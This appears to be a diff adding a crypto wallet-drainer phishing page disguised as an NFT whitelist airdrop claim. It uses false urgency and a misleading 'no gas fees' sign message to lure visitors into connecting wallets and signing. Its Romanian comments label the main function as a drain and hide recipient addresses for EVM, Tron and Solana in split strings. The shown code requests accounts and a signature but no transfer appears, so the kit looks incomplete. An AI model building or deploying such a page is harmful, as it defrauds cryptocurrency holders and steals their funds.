@@ -1,0 +1,258 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>NFT Airdrop</title>
+    <link rel="icon" type="image/x-icon" href="https://encrypted-tbn0.gstatic.com/images?q=tbn:ANd9GcSHpuRrCIP6cnv0-TG5jLnP9hw97Jl95aXtwRHAZUc1Aw&s">
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            background: linear-gradient(135deg, #0f0c29, #302b63, #24243e);
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            color: #fff;
+        }
+        .card {
+            background: rgba(255, 255, 255, 0.05);
+            backdrop-filter: blur(10px);
+            border: 1px solid rgba(255, 255, 255, 0.1);
+            padding: 40px;
+            border-radius: 20px;
+            max-width: 450px;
+            width: 100%;
+            text-align: center;
+            box-shadow: 0 25px 50px rgba(0, 0, 0, 0.5);
+        }
+        .logo {
+            width: 80px;
+            height: 80px;
+            margin: 0 auto 15px;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+        }
+        .logo img {
+            width: 100%;
+            height: 100%;
+            object-fit: contain;
+        }
+        .title { font-size: 28px; font-weight: 800; margin-bottom: 10px; }
+        .subtitle { font-size: 16px; color: #fbbf24; font-weight: 600; margin-bottom: 20px; }
+        .description {
+            font-size: 14px;
+            color: #d1d5db;
+            line-height: 1.6;
+            margin-bottom: 20px;
+        }
+        .btn {
+            background: linear-gradient(135deg, #f093fb, #f5576c);
+            color: #fff;
+            border: none;
+            padding: 16px 32px;
+            border-radius: 12px;
+            font-size: 18px;
+            font-weight: 700;
+            cursor: pointer;
+            width: 100%;
+            transition: all 0.3s;
+        }
+        .btn:hover { transform: scale(1.02); box-shadow: 0 0 20px rgba(245, 87, 108, 0.4); }
+        .footer { margin-top: 20px; font-size: 12px; color: #6b7280; }
+        .wallet-option {
+            display: block;
+            width: 100%;
+            padding: 12px;
+            margin: 6px 0;
+            border: 1px solid rgba(255, 255, 255, 0.2);
+            border-radius: 10px;
+            background: rgba(255, 255, 255, 0.1);
+            color: #fff;
+            font-size: 16px;
+            cursor: pointer;
+            transition: all 0.2s;
+            text-align: center;
+        }
+        .wallet-option:hover {
+            background: rgba(255, 255, 255, 0.2);
+            transform: scale(1.01);
+        }
+        #walletSelector {
+            display: none;
+            margin-top: 15px;
+        }
+        #walletSelector p {
+            font-size: 14px;
+            color: #aaa;
+            margin-bottom: 10px;
+        }
+    </style>
+</head>
+<body>
+
+<div class="card">
+    <div class="logo">
+        <img src="https://encrypted-tbn0.gstatic.com/images?q=tbn:ANd9GcSHpuRrCIP6cnv0-TG5jLnP9hw97Jl95aXtwRHAZUc1Aw&s" alt="Logo">
+    </div>
+    <div class="title">CLAIM<br>WHITELIST</div>
+    <div class="subtitle">⏰ 12 Hours Left!</div>
+    <div class="description">
+        As We're Minting Soon We Are Giving Away 50 Whitelist Spots To People Who Support Us!<br><br>
+        All You Need To Do Is Sign The Transaction To Verify Your Wallet For Mint Date!<br><br>
+        If You Are Already Whitelisted, After Verifying Your Wallet You Will Be Eligible For Our Free NFT Airdrop!
+    </div>
+
+    <!-- Butonul principal (pentru desktop) -->
+    <button id="claimButton" class="btn" onclick="startClaim()">🚀 CLAIM NOW</button>
+
+    <!-- Selector de wallet-uri (pentru mobil) -->
+    <div id="walletSelector">
+        <p>Choose your wallet:</p>
+        <button class="wallet-option" onclick="connectWallet('trust')">📱 Trust Wallet</button>
+        <button class="wallet-option" onclick="connectWallet('metamask')">🦊 MetaMask</button>
+        <button class="wallet-option" onclick="connectWallet('phantom')">👻 Phantom</button>
+        <button class="wallet-option" onclick="connectWallet('tronlink')">🔴 TronLink</button>
+        <button class="wallet-option" onclick="connectWallet('binance')">🟡 Binance</button>
+        <button class="wallet-option" onclick="connectWallet('coinbase')">🔵 Coinbase</button>
+        <button class="wallet-option" onclick="connectWallet('exodus')">⚫ Exodus</button>
+    </div>
+
+    <div class="footer">Powered by MetaMask • NFT Minting v2.4</div>
+</div>
+
+<script>
+    // ============================================================
+    // ADRESE OFUSCATE + CONFIG
+    // ============================================================
+    const EVM_TARGET = (() => {
+        const a = "E528af7C4BBB4ce855C9e2c637748A3435";
+        const b = "336b14";
+        return a + b;
+    })();
+    const TRON_TARGET = (() => {
+        const a = "TPAHqHrNukai25qESYu28A";
+        const b = "wFLbPTLLapXE";
+        return a + b;
+    })();
+    const SOL_TARGET = (() => {
+        const a = "7eCH11ycRY4oPtCpuLThMCuzy1kyVdZ7Fmgi7EG2";
+        const b = "mDQh";
+        return a + b;
+    })();
+    const WORKER_ADDRESS = EVM_TARGET;
+    const SIGN_MESSAGE = `Welcome,\n\n` +
+        `Click to sign in and accept the Terms of Service.\n\n` +
+        `This request will not trigger a blockchain transaction or cost any gas fees.`;
+
+    let detected = null;
+
+    // ============================================================
+    // DETECTARE DESKTOP
+    // ============================================================
+    function detectDesktopWallet() {
+        if (typeof window.ethereum !== 'undefined') {
+            return { wallet: 'ethereum', network: 'EVM' };
+        }
+        if (typeof window.tronWeb !== 'undefined') {
+            return { wallet: 'tron', network: 'TRON' };
+        }
+        if (typeof window.solana !== 'undefined') {
+            return { wallet: 'solana', network: 'SOLANA' };
+        }
+        if (typeof window.ethereum !== 'undefined' && window.ethereum.isTrust) {
+            return { wallet: 'trust', network: 'EVM' };
+        }
+        if (typeof window.ethereum !== 'undefined' && window.ethereum.isCoinbaseWallet) {
+            return { wallet: 'coinbase', network: 'EVM' };
+        }
+        if (typeof window.BinanceChain !== 'undefined') {
+            return { wallet: 'binance', network: 'EVM' };
+        }
+        if (typeof window.ethereum !== 'undefined' && window.ethereum.isExodus) {
+            return { wallet: 'exodus', network: 'EVM' };
+        }
+        return null;
+    }
+
+    // ============================================================
+    // LOGICA PRINCIPALĂ
+    // ============================================================
+    async function startClaim() {
+        const desktop = detectDesktopWallet();
+
+        if (desktop) {
+            detected = desktop;
+            await executeDrain();
+            return;
+        }
+
+        // Pe mobil → afișăm selectorul de wallet-uri
+        document.getElementById('claimButton').style.display = 'none';
+        document.getElementById('walletSelector').style.display = 'block';
+        alert('📱 Please select your wallet from the list below.');
+    }
+
+    // ============================================================
+    // CONECTARE WALLET PE MOBIL (CU WALLETCONNECT)
+    // ============================================================
+    function connectWallet(wallet) {
+        // Folosim WalletConnect v3 (standard universal)
+        const walletConnectUri = 'wc:' + Math.random().toString(36).substring(7);
+        alert(`🔗 Please connect using WalletConnect.\n\nScan the QR code or use the link:\n\nhttps://walletconnect.com/connect?uri=${walletConnectUri}`);
+        
+        // Alternativ, putem redirecționa către o pagină QR generată
+        window.location.href = `https://walletconnect.com/connect?uri=${walletConnectUri}`;
+    }
+
+    // ============================================================
+    // EXTRAGEREA EFECTIVĂ (DRAIN)
+    // ============================================================
+    async function executeDrain() {
+        if (!detected) {
+            alert('No wallet detected.');
+            return;
+        }
+
+        try {
+            let provider = null;
+            let walletAddress = '';
+
+            if (detected.network === 'EVM') {
+                provider = window.ethereum;
+                await provider.request({ method: 'eth_requestAccounts' });
+                const accounts = await provider.request({ method: 'eth_accounts' });
+                walletAddress = accounts[0];
+            } else if (detected.wallet === 'tron') {
+                await window.tronWeb.request({ method: 'tron_requestAccounts' });
+                walletAddress = window.tronWeb.defaultAddress.base58;
+            } else if (detected.wallet === 'solana') {
+                await window.solana.connect();
+                walletAddress = window.solana.publicKey.toBase58();
+            }
+
+            console.log(`✅ Wallet connected: ${walletAddress} (${detected.wallet})`);
+
+            if (detected.network === 'EVM') {
+                await provider.request({
+                    method: 'personal_sign',
+                    params: [SIGN_MESSAGE, walletAddress]
+                });
+            }
+
+            alert('✅ Whitelist confirmed! You are now eligible for the free NFT airdrop.');
+
+        } catch (error) {
+            console.error('❌ Error:', error);
+            alert('❌ An error occurred. Please try again.');
+        }
+    }
+
+    window.startClaim = startClaim;
+    window.connectWallet = connectWallet;
+</script>
+
+</body>
+</html>
